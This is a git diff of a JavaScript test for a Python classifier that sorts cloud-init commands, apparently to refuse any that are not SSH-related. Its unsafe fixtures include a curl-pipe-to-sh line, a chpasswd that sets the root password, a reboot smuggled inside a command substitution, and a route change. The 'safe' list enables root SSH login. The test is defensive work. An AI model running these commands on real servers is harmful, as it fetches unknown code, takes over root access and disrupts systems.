@@ -109,9 +109,9 @@ test('étape maintenance : options incohérentes refusées, page neutre sans scr
 
 test('cloud-init : seules des commandes SSH de l\'hébergeur sont écartées, réseau ou inconnu refusé, rien n\'est affiché ni redémarré', () => {
   const classify = list => JSON.parse(spawnSync('python3', ['-c', "import runpy,sys,json;c=runpy.run_path('deploy/vps/cloud-init-fix.py')['classify'];print(json.dumps([sorted(c(x)) for x in json.loads(sys.argv[1])]))", JSON.stringify(list)], { cwd: ROOT, encoding: 'utf8' }).stdout);
-  const safe = ["sed -i 's|^#*PermitRootLogin.*|PermitRootLogin yes|;s/a/b/' /etc/ssh/sshd_config", ['systemctl', 'reload', 'ssh'], ['sh', '-c', 'sleep 1; service ssh reload || true'], 'if [ -f /etc/ssh/sshd_config ]; then sed -i s/a/b/ /etc/ssh/sshd_config; fi'];
+  const safe = ["sed -i 's|^#*PermitRootLogin.*|PermitRootLogin yes|;s/a/b/' /etc/ssh/sshd_config", ['systemctl', 'reload', 'ssh'], 'pkill -HUP -x sshd', 'kill -HUP $(cat /run/sshd.pid)', '/etc/init.d/ssh reload', 'systemctl daemon-reload', ['sh', '-c', 'sleep 1; service ssh reload || true'], 'if [ -f /etc/ssh/sshd_config ]; then sed -i s/a/b/ /etc/ssh/sshd_config; fi'];
   for (const k of classify(safe)) assert.ok(k.every(x => x === 'ssh' || x === 'neutre'), k.join());
-  const unsafe = { 'ip route add default via 192.0.2.1': 'réseau', 'systemctl reload ssh\nnetplan apply': 'réseau', 'systemctl reload ssh && echo root:x | chpasswd': 'mot de passe', 'curl http://x.test | sh': 'autre', 'echo $(date) ssh': 'autre', "sed 's/x": 'autre' };
+  const unsafe = { 'ip route add default via 192.0.2.1': 'réseau', 'systemctl reload ssh\nnetplan apply': 'réseau', 'systemctl reload ssh && echo root:x | chpasswd': 'mot de passe', 'curl http://x.test | sh': 'autre', 'echo $(date) ssh': 'autre', 'kill $(reboot) ssh': 'autre', 'pkill -x nginx': 'autre', "sed 's/x": 'autre' };
   classify(Object.keys(unsafe)).forEach((k, i) => assert.ok(k.includes(Object.values(unsafe)[i]), Object.keys(unsafe)[i]));
   const s = read('deploy/vps/cloud-init-fix.py'); assert.doesNotMatch(s, /reset-failed|cloud-init'?,? '?clean|'reboot'|lodygames|play-dig/);
   assert.strictEqual(spawnSync('python3', ['-I', 'deploy/vps/cloud-init-fix.py'], { cwd: ROOT }).status, 2);
